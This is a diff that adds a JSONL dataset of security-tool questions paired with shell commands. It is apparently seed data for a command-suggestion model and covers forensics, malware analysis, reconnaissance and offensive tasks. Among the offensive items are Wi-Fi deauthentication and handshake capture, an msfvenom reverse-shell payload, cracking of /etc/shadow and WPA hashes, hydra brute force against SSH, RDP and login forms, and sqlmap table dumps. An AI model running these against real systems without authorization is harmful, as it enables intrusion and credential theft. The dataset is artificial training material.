@@ -1,0 +1,230 @@
+{"cmd": "airmon-ng", "question": "put wlan0 into monitor mode", "command": "sudo airmon-ng start wlan0", "source": "secask-seed"}
+{"cmd": "airmon-ng", "question": "restore the interface afterwards", "command": "sudo airmon-ng stop wlan0mon", "source": "secask-seed"}
+{"cmd": "airmon-ng", "question": "kill interfering processes first", "command": "sudo airmon-ng check kill", "source": "secask-seed"}
+{"cmd": "airodump-ng", "question": "scan all visible wireless networks", "command": "sudo airodump-ng wlan0mon", "source": "secask-seed"}
+{"cmd": "airodump-ng", "question": "capture one network's traffic for a handshake", "command": "sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon", "source": "secask-seed"}
+{"cmd": "aireplay-ng", "question": "force a client to reconnect so airodump captures the handshake", "command": "sudo aireplay-ng -0 3 -a AA:BB:CC:DD:EE:FF wlan0mon", "source": "secask-seed"}
+{"cmd": "msfvenom", "question": "list available payloads", "command": "msfvenom --list payloads | grep linux", "source": "secask-seed"}
+{"cmd": "msfvenom", "question": "generate a Linux reverse shell binary for an authorized test", "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f elf -o shell.elf", "source": "secask-seed"}
+{"cmd": "rabin2", "question": "show binary metadata", "command": "rabin2 -I suspicious.elf", "source": "secask-seed"}
+{"cmd": "rabin2", "question": "list imported functions", "command": "rabin2 -i suspicious.elf", "source": "secask-seed"}
+{"cmd": "rabin2", "question": "list strings with sections", "command": "rabin2 -z suspicious.elf", "source": "secask-seed"}
+{"cmd": "capinfos", "question": "show metadata of a capture file", "command": "capinfos capture.pcap", "source": "secask-seed"}
+{"cmd": "mmls", "question": "show the partition table of a disk image", "command": "mmls disk.img", "source": "secask-seed"}
+{"cmd": "icat", "question": "recover a file by inode", "command": "icat -o 2048 disk.img 128 > recovered.bin", "source": "secask-seed"}
+{"cmd": "tsk_recover", "question": "recover all files of an image into a directory", "command": "tsk_recover -e disk.img recovered/", "source": "secask-seed"}
+{"cmd": "unshadow", "question": "combine passwd and shadow for cracking", "command": "unshadow passwd.txt shadow.txt > myshadow.txt", "source": "secask-seed"}
+{"cmd": "zip2john", "question": "extract the hash of a protected zip", "command": "zip2john secret.zip > zip.hash && john zip.hash", "source": "secask-seed"}
+{"cmd": "psort.py", "question": "export a timeline to CSV", "command": "psort.py -o l2tcsv -w timeline.csv timeline.plaso", "source": "secask-seed"}
+{"cmd": "hcxpcapngtool", "question": "convert a capture for hashcat cracking", "command": "hcxpcapngtool -o capture.hc22000 capture.pcapng && hashcat -m 22000 capture.hc22000 /usr/share/wordlists/rockyou.txt", "source": "secask-seed"}
+{"cmd": "grep", "question": "find URLs inside a binary's strings output", "command": "strings -a malware.exe | grep -E 'https?://'", "source": "secask-seed"}
+{"cmd": "grep", "question": "search logs recursively for an IP", "command": "grep -r '10.0.0.5' /var/log/ -n", "source": "secask-seed"}
+{"cmd": "sort", "question": "merge and deduplicate subdomain lists", "command": "cat subs.txt amass.txt | sort -u > all-subs.txt", "source": "secask-seed"}
+{"cmd": "sort", "question": "count unique DNS queries", "command": "tshark -r capture.pcap -Y dns -T fields -e dns.qry.name | sort | uniq -c | sort -rn | head", "source": "secask-seed"}
+{"cmd": "uniq", "question": "rank values by frequency", "command": "sort input.txt | uniq -c | sort -rn | head -20", "source": "secask-seed"}
+{"cmd": "head", "question": "preview the first strings of a binary", "command": "strings -a binary | head -50", "source": "secask-seed"}
+{"cmd": "tail", "question": "watch the auth log live during a test", "command": "tail -f /var/log/auth.log", "source": "secask-seed"}
+{"cmd": "cat", "question": "merge subdomain lists", "command": "cat subs1.txt subs2.txt | sort -u > all.txt", "source": "secask-seed"}
+{"cmd": "awk", "question": "extract just IPs from nmap output", "command": "grep 'Nmap scan report' scan.txt | awk '{print $NF}'", "source": "secask-seed"}
+{"cmd": "awk", "question": "pull the first field of host:port results", "command": "cat open.txt | awk -F: '{print $1}' | sort -u", "source": "secask-seed"}
+{"cmd": "sed", "question": "strip comments and blank lines from a list", "command": "sed '/^#/d; /^$/d' targets.txt", "source": "secask-seed"}
+{"cmd": "cut", "question": "extract usernames from /etc/passwd format", "command": "cut -d: -f1 passwd.txt", "source": "secask-seed"}
+{"cmd": "sha256sum", "question": "fingerprint a suspicious file", "command": "sha256sum suspicious.elf", "source": "secask-seed"}
+{"cmd": "sha256sum", "question": "hash a whole evidence directory", "command": "sha256sum evidence/* > hashes.txt", "source": "secask-seed"}
+{"cmd": "curl", "question": "inspect what a server actually returns", "command": "curl -sv https://testsite -o /dev/null", "source": "secask-seed"}
+{"cmd": "curl", "question": "probe an endpoint with a custom header", "command": "curl -s -H 'X-Forwarded-For: 127.0.0.1' http://testsite/admin", "source": "secask-seed"}
+{"cmd": "wget", "question": "download a wordlist", "command": "wget -q https://example.com/rockyou.txt", "source": "secask-seed"}
+{"cmd": "wc", "question": "count discovered subdomains", "command": "wc -l all-subs.txt", "source": "secask-seed"}
+{"cmd": "less", "question": "page through disassembly output", "command": "objdump -d -M intel binary | less", "source": "secask-seed"}
+{"cmd": "msfconsole", "question": "start the Metasploit console", "command": "msfconsole -q", "source": "secask-seed"}
+{"cmd": "msfconsole", "question": "search for an exploit module from the shell", "command": "msfconsole -q -x 'search eternalblue; exit'", "source": "secask-seed"}
+{"cmd": "msfconsole", "question": "run a scripted module sequence non-interactively", "command": "msfconsole -q -r engagement.rc", "source": "secask-seed"}
+{"cmd": "msfconsole", "question": "generate a payload with msfvenom", "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f elf -o shell.elf", "source": "secask-seed"}
+{"cmd": "searchsploit", "question": "find public exploits for a software version", "command": "searchsploit apache 2.4.49", "source": "secask-seed"}
+{"cmd": "searchsploit", "question": "copy an exploit locally to study it", "command": "searchsploit -m 50383", "source": "secask-seed"}
+{"cmd": "searchsploit", "question": "look at an exploit without copying", "command": "searchsploit -x 50383", "source": "secask-seed"}
+{"cmd": "pwn", "question": "interact with a vulnerable binary from Python", "command": "python3 -c \"from pwn import *; p = process('./vuln'); p.sendline(cyclic(200)); p.interactive()\"", "source": "secask-seed"}
+{"cmd": "pwn", "question": "check a binary's security properties", "command": "pwn checksec ./vuln", "source": "secask-seed"}
+{"cmd": "pwn", "question": "find where a crash pattern lands in a register", "command": "pwn cyclic -l 0x6161616c", "source": "secask-seed"}
+{"cmd": "ROPgadget", "question": "find gadgets in a binary", "command": "ROPgadget --binary ./vuln | head -40", "source": "secask-seed"}
+{"cmd": "ROPgadget", "question": "find pop rdi gadgets without null bytes", "command": "ROPgadget --binary ./vuln --only 'pop|ret' --badbytes '00|0a' | grep 'pop rdi'", "source": "secask-seed"}
+{"cmd": "ROPgadget", "question": "locate a useful string's address", "command": "ROPgadget --binary ./vuln --string '/bin/sh'", "source": "secask-seed"}
+{"cmd": "checksec", "question": "check a binary's security mitigations", "command": "checksec --file ./vuln", "source": "secask-seed"}
+{"cmd": "vol", "question": "list running processes of a Windows memory dump", "command": "vol -f memory.raw windows.pslist", "source": "secask-seed"}
+{"cmd": "vol", "question": "list processes of a Linux memory dump", "command": "vol -f memory.raw linux.pslist", "source": "secask-seed"}
+{"cmd": "vol", "question": "find hidden or unlinked processes (rootkit sign)", "command": "vol -f memory.raw linux.psxview", "source": "secask-seed"}
+{"cmd": "vol", "question": "list bash history kept in memory", "command": "vol -f memory.raw linux.bash", "source": "secask-seed"}
+{"cmd": "vol", "question": "find network connections in a Linux dump", "command": "vol -f memory.raw linux.sockstat", "source": "secask-seed"}
+{"cmd": "vol", "question": "look for persistence-relevant artifacts on Windows", "command": "vol -f memory.raw windows.registry.printkey --key 'Software\\Microsoft\\Windows\\CurrentVersion\\Run'", "source": "secask-seed"}
+{"cmd": "vol", "question": "dump a suspicious process memory for analysis", "command": "vol -f memory.raw -o dumped/ linux.proc --pid 1234 --dump", "source": "secask-seed"}
+{"cmd": "fls", "question": "list partitions of a disk image", "command": "mmls disk.img", "source": "secask-seed"}
+{"cmd": "fls", "question": "list files in a filesystem inside an image", "command": "fls -o 2048 disk.img", "source": "secask-seed"}
+{"cmd": "fls", "question": "list files including deleted ones, recursively", "command": "fls -rd -o 2048 disk.img", "source": "secask-seed"}
+{"cmd": "fls", "question": "recover a file by its inode", "command": "icat -o 2048 disk.img 128 > recovered.bin", "source": "secask-seed"}
+{"cmd": "fls", "question": "build a filesystem timeline for plaso-style analysis", "command": "fls -m / -r -o 2048 disk.img > bodyfile.txt", "source": "secask-seed"}
+{"cmd": "fls", "question": "recover all files including deleted ones", "command": "tsk_recover -e disk.img recovered/", "source": "secask-seed"}
+{"cmd": "autopsy", "question": "start Autopsy", "command": "autopsy", "source": "secask-seed"}
+{"cmd": "foremost", "question": "carve images and documents out of a disk image", "command": "foremost -t jpg,png,pdf -i disk.img -o carved/", "source": "secask-seed"}
+{"cmd": "foremost", "question": "carve all known file types", "command": "foremost -t all -i memory_or_disk.img -o carved/", "source": "secask-seed"}
+{"cmd": "foremost", "question": "carve a memory capture for artifacts", "command": "foremost -t zip,pdf,exe -i memory.raw -o carved_mem/", "source": "secask-seed"}
+{"cmd": "scalpel", "question": "carve files with the default config", "command": "scalpel -c /etc/scalpel/scalpel.conf disk.img -o carved/", "source": "secask-seed"}
+{"cmd": "exiftool", "question": "read all metadata of a photo", "command": "exiftool photo.jpg", "source": "secask-seed"}
+{"cmd": "exiftool", "question": "extract GPS coordinates of photos", "command": "exiftool -gps:all -c '%.6f' photo.jpg", "source": "secask-seed"}
+{"cmd": "exiftool", "question": "scan a directory of files into JSON for analysis", "command": "exiftool -j -r /evidence/files/ > metadata.json", "source": "secask-seed"}
+{"cmd": "exiftool", "question": "check a document's author and editing history", "command": "exiftool report.docx", "source": "secask-seed"}
+{"cmd": "log2timeline.py", "question": "create a super timeline of a disk image", "command": "log2timeline.py timeline.plaso disk.img", "source": "secask-seed"}
+{"cmd": "log2timeline.py", "question": "export the timeline to CSV filtered by date", "command": "psort.py -o l2tcsv -w timeline.csv timeline.plaso --date '2024-01-01' --end_date '2024-12-31'", "source": "secask-seed"}
+{"cmd": "log2timeline.py", "question": "parse only browser artifacts", "command": "log2timeline.py --parsers 'chrome,firefox' browsers.plaso disk.img", "source": "secask-seed"}
+{"cmd": "tshark", "question": "extract all DNS queries from a PCAP", "command": "tshark -r capture.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name", "source": "secask-seed"}
+{"cmd": "tshark", "question": "list all hostnames requested over HTTP", "command": "tshark -r capture.pcap -Y http.request -T fields -e http.host -e http.request.uri", "source": "secask-seed"}
+{"cmd": "tshark", "question": "show protocol distribution of a capture", "command": "tshark -r capture.pcap -qz io,phs", "source": "secask-seed"}
+{"cmd": "tshark", "question": "follow TCP stream number 0 as text", "command": "tshark -r capture.pcap -qz follow,tcp,ascii,0", "source": "secask-seed"}
+{"cmd": "tshark", "question": "capture 100 packets of port 53 traffic", "command": "sudo tshark -i eth0 -f 'port 53' -c 100 -w dns.pcap", "source": "secask-seed"}
+{"cmd": "tshark", "question": "find which IPs talk the most in a capture", "command": "tshark -r capture.pcap -qz endpoints,ip", "source": "secask-seed"}
+{"cmd": "tshark", "question": "extract TLS server names (SNI) seen in a capture", "command": "tshark -r capture.pcap -Y tls.handshake.extensions_server_name -T fields -e tls.handshake.extensions_server_name", "source": "secask-seed"}
+{"cmd": "tcpdump", "question": "watch DNS queries live", "command": "sudo tcpdump -i any -n port 53", "source": "secask-seed"}
+{"cmd": "tcpdump", "question": "capture all traffic to a PCAP for later analysis", "command": "sudo tcpdump -i eth0 -w capture.pcap -s 0", "source": "secask-seed"}
+{"cmd": "tcpdump", "question": "watch HTTP requests in plain text", "command": "sudo tcpdump -i eth0 -A -n 'tcp port 80'", "source": "secask-seed"}
+{"cmd": "tcpdump", "question": "read back specific traffic from a capture file", "command": "tcpdump -r capture.pcap -n 'host 10.0.0.5 and port 443'", "source": "secask-seed"}
+{"cmd": "wireshark", "question": "open a capture file in the GUI", "command": "wireshark capture.pcap", "source": "secask-seed"}
+{"cmd": "wireshark", "question": "start capturing on eth0 immediately", "command": "sudo wireshark -i eth0 -k", "source": "secask-seed"}
+{"cmd": "zeek", "question": "generate protocol logs from a PCAP", "command": "zeek -r capture.pcap local", "source": "secask-seed"}
+{"cmd": "zeek", "question": "analyze a PCAP with JSON logs", "command": "zeek -r capture.pcap local LogAscii::use_json=T", "source": "secask-seed"}
+{"cmd": "zeek", "question": "extract only DNS analysis into logs", "command": "zeek -r capture.pcap protocols/dns/log-dns", "source": "secask-seed"}
+{"cmd": "suricata", "question": "scan a PCAP for known-bad signatures", "command": "suricata -r capture.pcap -c /etc/suricata/suricata.yaml -l logs/", "source": "secask-seed"}
+{"cmd": "suricata", "question": "scan with a single custom ruleset", "command": "suricata -r capture.pcap -S myrules.rules -l logs/", "source": "secask-seed"}
+{"cmd": "suricata", "question": "test config before deployment", "command": "suricata -T -c /etc/suricata/suricata.yaml", "source": "secask-seed"}
+{"cmd": "sherlock", "question": "find a username across social networks", "command": "sherlock targetuser", "source": "secask-seed"}
+{"cmd": "sherlock", "question": "search only specific sites", "command": "sherlock targetuser -s github -s twitter", "source": "secask-seed"}
+{"cmd": "sherlock", "question": "print only hits with CSV export", "command": "sherlock targetuser --print-found --csv", "source": "secask-seed"}
+{"cmd": "theHarvester", "question": "gather emails and subdomains of a domain", "command": "theHarvester -d example.com -b crtsh,duckduckgo -l 500", "source": "secask-seed"}
+{"cmd": "theHarvester", "question": "run all free sources and save results", "command": "theHarvester -d example.com -b all -f harvest", "source": "secask-seed"}
+{"cmd": "theHarvester", "question": "list available data sources", "command": "theHarvester -l", "source": "secask-seed"}
+{"cmd": "maigret", "question": "search a username on the most popular sites", "command": "maigret targetuser", "source": "secask-seed"}
+{"cmd": "maigret", "question": "search everywhere with an HTML report", "command": "maigret targetuser -a -H", "source": "secask-seed"}
+{"cmd": "spiderfoot", "question": "start the SpiderFoot web UI", "command": "spiderfoot -l 127.0.0.1:5001", "source": "secask-seed"}
+{"cmd": "hashcat", "question": "crack MD5 hashes with a wordlist", "command": "hashcat -m 0 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt", "source": "secask-seed"}
+{"cmd": "hashcat", "question": "crack NTLM hashes with rules applied to a wordlist", "command": "hashcat -m 1000 -a 0 ntlm.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule", "source": "secask-seed"}
+{"cmd": "hashcat", "question": "identify a hash type from examples", "command": "hashcat --example-hashes | less", "source": "secask-seed"}
+{"cmd": "hashcat", "question": "brute force a WPA handshake (mode 22000)", "command": "hashcat -m 22000 -a 3 capture.hc22000 '?d?d?d?d?d?d?d?d'", "source": "secask-seed"}
+{"cmd": "hashcat", "question": "crack a Linux shadow hash", "command": "hashcat -m 1800 -a 0 shadow.txt /usr/share/wordlists/rockyou.txt", "source": "secask-seed"}
+{"cmd": "hashcat", "question": "show cracked results afterwards", "command": "hashcat -m 0 --show hashes.txt", "source": "secask-seed"}
+{"cmd": "john", "question": "crack a shadow file with a wordlist", "command": "unshadow /etc/passwd shadow.txt > myshadow.txt && john --wordlist=/usr/share/wordlists/rockyou.txt myshadow.txt", "source": "secask-seed"}
+{"cmd": "john", "question": "crack a password-protected zip", "command": "zip2john secret.zip > zip.hash && john zip.hash", "source": "secask-seed"}
+{"cmd": "john", "question": "crack hashes with rules and show results", "command": "john --wordlist=/usr/share/wordlists/rockyou.txt --rules hashes.txt && john --show hashes.txt", "source": "secask-seed"}
+{"cmd": "hydra", "question": "brute force an SSH login", "command": "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.0.0.5", "source": "secask-seed"}
+{"cmd": "hydra", "question": "test an FTP service with a user list", "command": "hydra -L users.txt -P passwords.txt ftp://10.0.0.5 -t 4", "source": "secask-seed"}
+{"cmd": "hydra", "question": "attack an HTTP POST login form", "command": "hydra -l admin -P passwords.txt 10.0.0.5 http-post-form '/login.php:user=^USER^&pass=^PASS^:F=incorrect'", "source": "secask-seed"}
+{"cmd": "hydra", "question": "try passwords against RDP", "command": "hydra -l administrator -P passwords.txt rdp://10.0.0.5", "source": "secask-seed"}
+{"cmd": "cewl", "question": "build a wordlist from a website", "command": "cewl -w words.txt https://example.com", "source": "secask-seed"}
+{"cmd": "cewl", "question": "spider deeper and keep longer words", "command": "cewl -d 3 -m 6 -w words.txt https://example.com", "source": "secask-seed"}
+{"cmd": "cewl", "question": "collect words and email addresses", "command": "cewl -e --email_file emails.txt -w words.txt https://example.com", "source": "secask-seed"}
+{"cmd": "nmap", "question": "scan a network for open ports and identify running services", "command": "nmap -sV -sC -oN scan.txt 192.168.1.0/24", "source": "secask-seed"}
+{"cmd": "nmap", "question": "scan the most common ports of a single host quickly", "command": "nmap -F 192.168.1.10", "source": "secask-seed"}
+{"cmd": "nmap", "question": "scan all ports of a host with service detection", "command": "nmap -p- -sV --min-rate 1000 10.0.0.5", "source": "secask-seed"}
+{"cmd": "nmap", "question": "discover live hosts on a network without port scanning", "command": "nmap -sn 192.168.1.0/24", "source": "secask-seed"}
+{"cmd": "nmap", "question": "detect the operating system and services of a target", "command": "sudo nmap -O -sV 192.168.1.10", "source": "secask-seed"}
+{"cmd": "nmap", "question": "scan specific ports", "command": "nmap -p 22,80,443 192.168.1.10", "source": "secask-seed"}
+{"cmd": "nmap", "question": "scan targets listed in a file", "command": "nmap -iL targets.txt -oA results", "source": "secask-seed"}
+{"cmd": "nmap", "question": "check hosts for known vulnerabilities with scripts", "command": "nmap --script vuln 192.168.1.10", "source": "secask-seed"}
+{"cmd": "masscan", "question": "scan a subnet for web servers very fast", "command": "sudo masscan -p80,443 192.168.1.0/24 --rate 1000", "source": "secask-seed"}
+{"cmd": "masscan", "question": "scan all TCP ports of one host", "command": "sudo masscan -p1-65535 10.0.0.5 --rate 5000", "source": "secask-seed"}
+{"cmd": "masscan", "question": "scan with banner grabbing and JSON output", "command": "sudo masscan -p22,80,443 10.0.0.0/24 --banners -oJ results.json", "source": "secask-seed"}
+{"cmd": "rustscan", "question": "scan all ports of a host quickly", "command": "rustscan -a 10.0.0.5", "source": "secask-seed"}
+{"cmd": "rustscan", "question": "scan then hand open ports to nmap for service detection", "command": "rustscan -a 10.0.0.5 -- -sC -sV", "source": "secask-seed"}
+{"cmd": "rustscan", "question": "scan multiple hosts with a bigger timeout", "command": "rustscan -a 10.0.0.5,10.0.0.6 -t 2000", "source": "secask-seed"}
+{"cmd": "amass", "question": "passively enumerate subdomains of a domain", "command": "amass enum -passive -d example.com", "source": "secask-seed"}
+{"cmd": "amass", "question": "enumerate subdomains actively and save to a file", "command": "amass enum -active -d example.com -o subdomains.txt", "source": "secask-seed"}
+{"cmd": "amass", "question": "brute force subdomains with a wordlist", "command": "amass enum -brute -w /usr/share/wordlists/subdomains.txt -d example.com", "source": "secask-seed"}
+{"cmd": "subfinder", "question": "find subdomains of a domain", "command": "subfinder -d example.com", "source": "secask-seed"}
+{"cmd": "subfinder", "question": "find subdomains quietly into a file", "command": "subfinder -d example.com -silent -o subs.txt", "source": "secask-seed"}
+{"cmd": "subfinder", "question": "enumerate several domains from a file", "command": "subfinder -dL domains.txt -o subs.txt", "source": "secask-seed"}
+{"cmd": "assetfinder", "question": "find domains and subdomains related to a domain", "command": "assetfinder example.com", "source": "secask-seed"}
+{"cmd": "assetfinder", "question": "find only subdomains of a domain", "command": "assetfinder -subs-only example.com", "source": "secask-seed"}
+{"cmd": "httpx", "question": "check which subdomains respond to HTTP and what they run", "command": "httpx -l subs.txt -sc -title -td -silent", "source": "secask-seed"}
+{"cmd": "httpx", "question": "probe one host with title and technology detection", "command": "httpx -u https://example.com -title -td -sc", "source": "secask-seed"}
+{"cmd": "httpx", "question": "pipe subdomains into httpx", "command": "subfinder -d example.com -silent | httpx -sc -title", "source": "secask-seed"}
+{"cmd": "naabu", "question": "scan the top 100 ports of a host", "command": "naabu -host 10.0.0.5 -tp 100", "source": "secask-seed"}
+{"cmd": "naabu", "question": "scan hosts from a file with SYN scan", "command": "sudo naabu -l hosts.txt -s s -o open.txt", "source": "secask-seed"}
+{"cmd": "naabu", "question": "pipe subdomains into port scanning", "command": "subfinder -d example.com -silent | naabu -silent", "source": "secask-seed"}
+{"cmd": "radare2", "question": "open a binary for analysis", "command": "radare2 -A suspicious.elf", "source": "secask-seed"}
+{"cmd": "radare2", "question": "list functions of a binary without interactivity", "command": "radare2 -q -c 'aaa; afl' suspicious.elf", "source": "secask-seed"}
+{"cmd": "radare2", "question": "print binary metadata", "command": "rabin2 -I suspicious.elf", "source": "secask-seed"}
+{"cmd": "radare2", "question": "extract strings from binary sections", "command": "rabin2 -z suspicious.elf", "source": "secask-seed"}
+{"cmd": "cutter", "question": "open a binary in the Cutter GUI", "command": "cutter suspicious.elf", "source": "secask-seed"}
+{"cmd": "cutter", "question": "open with automated full analysis", "command": "cutter -A suspicious.elf", "source": "secask-seed"}
+{"cmd": "ghidra", "question": "start the Ghidra GUI", "command": "ghidra", "source": "secask-seed"}
+{"cmd": "ghidra", "question": "analyze a binary headless and export a decompilation", "command": "analyzeHeadless /tmp/ghproj projname -import suspicious.elf -postscript DecompileScript.java", "source": "secask-seed"}
+{"cmd": "analyzeHeadless", "question": "batch-analyze a binary into a temporary project", "command": "analyzeHeadless /tmp/ghproj testproj -import suspicious.elf -deleteProject -log ghidra.log", "source": "secask-seed"}
+{"cmd": "analyzeHeadless", "question": "import many binaries for scripted analysis", "command": "analyzeHeadless /tmp/ghproj corpus -import /samples/ -recursive", "source": "secask-seed"}
+{"cmd": "gdb", "question": "debug a program", "command": "gdb -q ./vuln", "source": "secask-seed"}
+{"cmd": "gdb", "question": "examine a crash core dump", "command": "gdb -q ./vuln core", "source": "secask-seed"}
+{"cmd": "gdb", "question": "run gdb commands non-interactively", "command": "gdb -q --batch -ex 'break main' -ex run -ex 'info registers' --args ./vuln input.txt", "source": "secask-seed"}
+{"cmd": "gdb", "question": "attach to a running process", "command": "sudo gdb -p 1234", "source": "secask-seed"}
+{"cmd": "yara", "question": "scan a file with a YARA rule", "command": "yara rules.yar suspicious.bin", "source": "secask-seed"}
+{"cmd": "yara", "question": "scan a directory recursively and show matching strings", "command": "yara -rs rules.yar /samples/", "source": "secask-seed"}
+{"cmd": "yara", "question": "scan a running process memory", "command": "sudo yara rules.yar 1234", "source": "secask-seed"}
+{"cmd": "binwalk", "question": "list what is inside a firmware image", "command": "binwalk firmware.bin", "source": "secask-seed"}
+{"cmd": "binwalk", "question": "extract everything found in the image", "command": "binwalk -e firmware.bin", "source": "secask-seed"}
+{"cmd": "binwalk", "question": "recursively extract nested layers", "command": "binwalk -eM firmware.bin", "source": "secask-seed"}
+{"cmd": "binwalk", "question": "check whether parts are encrypted or compressed", "command": "binwalk -E firmware.bin", "source": "secask-seed"}
+{"cmd": "upx", "question": "check if a binary is UPX packed", "command": "upx -l suspicious.elf", "source": "secask-seed"}
+{"cmd": "upx", "question": "unpack a UPX-packed binary", "command": "upx -d suspicious.elf -o unpacked.elf", "source": "secask-seed"}
+{"cmd": "diec", "question": "identify what a binary is packed or compiled with", "command": "diec suspicious.elf", "source": "secask-seed"}
+{"cmd": "diec", "question": "scan with entropy information", "command": "diec -e suspicious.elf", "source": "secask-seed"}
+{"cmd": "file", "question": "identify what kind of file something is", "command": "file suspicious.elf", "source": "secask-seed"}
+{"cmd": "file", "question": "get machine-readable type output", "command": "file -i suspicious.elf", "source": "secask-seed"}
+{"cmd": "strings", "question": "extract readable strings from a binary", "command": "strings -a suspicious.elf | head -50", "source": "secask-seed"}
+{"cmd": "strings", "question": "extract strings with their offsets", "command": "strings -a -t x suspicious.elf", "source": "secask-seed"}
+{"cmd": "strings", "question": "extract UTF-16 strings (common in Windows malware)", "command": "strings -a -e l malware.exe", "source": "secask-seed"}
+{"cmd": "strings", "question": "hunt for URLs and IPs in a binary", "command": "strings -a malware.exe | grep -E 'https?://'", "source": "secask-seed"}
+{"cmd": "readelf", "question": "examine everything about an ELF binary", "command": "readelf -a suspicious.elf | less", "source": "secask-seed"}
+{"cmd": "readelf", "question": "check what libraries a binary needs", "command": "readelf -d suspicious.elf | grep NEEDED", "source": "secask-seed"}
+{"cmd": "readelf", "question": "see the entry point and architecture", "command": "readelf -h suspicious.elf", "source": "secask-seed"}
+{"cmd": "objdump", "question": "disassemble a binary in Intel syntax", "command": "objdump -d -M intel suspicious.elf | less", "source": "secask-seed"}
+{"cmd": "objdump", "question": "list imported (dynamic) functions", "command": "objdump -T suspicious.elf", "source": "secask-seed"}
+{"cmd": "objdump", "question": "dump a specific section", "command": "objdump -s -j .rodata suspicious.elf", "source": "secask-seed"}
+{"cmd": "nm", "question": "list symbols of a binary", "command": "nm -C suspicious.elf | head", "source": "secask-seed"}
+{"cmd": "nm", "question": "list only imported functions", "command": "nm -D suspicious.elf | grep ' U '", "source": "secask-seed"}
+{"cmd": "nm", "question": "check whether a binary is stripped", "command": "nm suspicious.elf", "source": "secask-seed"}
+{"cmd": "strace", "question": "trace what a program does at syscall level", "command": "strace -o trace.txt -f ./program", "source": "secask-seed"}
+{"cmd": "strace", "question": "trace only file and network activity", "command": "strace -f -e trace=network,openat -o net_file.txt ./program", "source": "secask-seed"}
+{"cmd": "strace", "question": "watch a running process", "command": "sudo strace -p 1234", "source": "secask-seed"}
+{"cmd": "ltrace", "question": "trace library calls of a program", "command": "ltrace -o ltrace.txt ./program", "source": "secask-seed"}
+{"cmd": "xxd", "question": "inspect the first bytes of a file", "command": "xxd suspicious.bin | head -20", "source": "secask-seed"}
+{"cmd": "xxd", "question": "look at bytes at a specific offset", "command": "xxd -s 0x1000 -l 256 suspicious.bin", "source": "secask-seed"}
+{"cmd": "sqlmap", "question": "test a GET parameter for SQL injection", "command": "sqlmap -u 'http://testsite/page.php?id=1' --batch", "source": "secask-seed"}
+{"cmd": "sqlmap", "question": "list the databases behind a vulnerable page", "command": "sqlmap -u 'http://testsite/page.php?id=1' --dbs --batch", "source": "secask-seed"}
+{"cmd": "sqlmap", "question": "dump a specific table", "command": "sqlmap -u 'http://testsite/page.php?id=1' -D mydb -T users --dump --batch", "source": "secask-seed"}
+{"cmd": "sqlmap", "question": "test a login form using a saved request", "command": "sqlmap -r request.txt -p username --batch", "source": "secask-seed"}
+{"cmd": "sqlmap", "question": "test POST data", "command": "sqlmap -u 'http://testsite/login' --data='user=a&pass=b' --batch", "source": "secask-seed"}
+{"cmd": "gobuster", "question": "enumerate directories of a web server", "command": "gobuster dir -u http://testsite -w /usr/share/wordlists/dirb/common.txt", "source": "secask-seed"}
+{"cmd": "gobuster", "question": "enumerate directories including php and txt files", "command": "gobuster dir -u http://testsite -w /usr/share/wordlists/dirb/common.txt -x php,txt", "source": "secask-seed"}
+{"cmd": "gobuster", "question": "brute force subdomains of a domain", "command": "gobuster dns -d example.com -w /usr/share/wordlists/subdomains.txt", "source": "secask-seed"}
+{"cmd": "gobuster", "question": "fuzz a parameter with a wordlist", "command": "gobuster fuzz -u 'http://testsite/item.php?id=FUZZ' -w ids.txt", "source": "secask-seed"}
+{"cmd": "ffuf", "question": "enumerate directories and files of a web server", "command": "ffuf -u http://testsite/FUZZ -w /usr/share/wordlists/dirb/common.txt", "source": "secask-seed"}
+{"cmd": "ffuf", "question": "enumerate files with extensions, auto-filtering junk responses", "command": "ffuf -u http://testsite/FUZZ -w /usr/share/wordlists/dirb/common.txt -e .php,.txt -ac", "source": "secask-seed"}
+{"cmd": "ffuf", "question": "fuzz virtual hosts on a server", "command": "ffuf -u http://10.0.0.5 -H 'Host: FUZZ.testsite' -w /usr/share/wordlists/subdomains.txt -fs 1234", "source": "secask-seed"}
+{"cmd": "ffuf", "question": "fuzz a POST parameter", "command": "ffuf -u http://testsite/login -X POST -d 'user=admin&pass=FUZZ' -w passwords.txt -fc 401", "source": "secask-seed"}
+{"cmd": "ffuf", "question": "brute force subdomains over DNS-style host fuzzing with rate limit", "command": "ffuf -u http://testsite -H 'Host: FUZZ.testsite' -w subs.txt -rate 100 -ac", "source": "secask-seed"}
+{"cmd": "feroxbuster", "question": "recursively enumerate a web server's content", "command": "feroxbuster -u http://testsite -w /usr/share/wordlists/dirb/common.txt", "source": "secask-seed"}
+{"cmd": "feroxbuster", "question": "enumerate with file extensions and output to a file", "command": "feroxbuster -u http://testsite -x php txt -o found.txt", "source": "secask-seed"}
+{"cmd": "nikto", "question": "scan a web server for known issues", "command": "nikto -h http://testsite", "source": "secask-seed"}
+{"cmd": "nikto", "question": "scan an HTTPS server and save a text report", "command": "nikto -h https://testsite -ssl -o nikto.txt -Format txt", "source": "secask-seed"}
+{"cmd": "whatweb", "question": "identify what technologies a website uses", "command": "whatweb https://example.com", "source": "secask-seed"}
+{"cmd": "whatweb", "question": "fingerprint many hosts verbosely", "command": "whatweb -i hosts.txt -v", "source": "secask-seed"}
+{"cmd": "burpsuite", "question": "start Burp Suite", "command": "burpsuite", "source": "secask-seed"}
+{"cmd": "burpsuite", "question": "open an existing project", "command": "burpsuite --project-file engagement.burp", "source": "secask-seed"}
+{"cmd": "zaproxy", "question": "start ZAP as a GUI", "command": "zaproxy", "source": "secask-seed"}
+{"cmd": "zaproxy", "question": "run a quick baseline scan headless", "command": "zap-baseline.py -t http://testsite", "source": "secask-seed"}
+{"cmd": "aircrack-ng", "question": "put a wireless card into monitor mode", "command": "sudo airmon-ng start wlan0", "source": "secask-seed"}
+{"cmd": "aircrack-ng", "question": "capture traffic of nearby networks", "command": "sudo airodump-ng wlan0mon", "source": "secask-seed"}
+{"cmd": "aircrack-ng", "question": "capture a specific network's handshake", "command": "sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w handshake wlan0mon", "source": "secask-seed"}
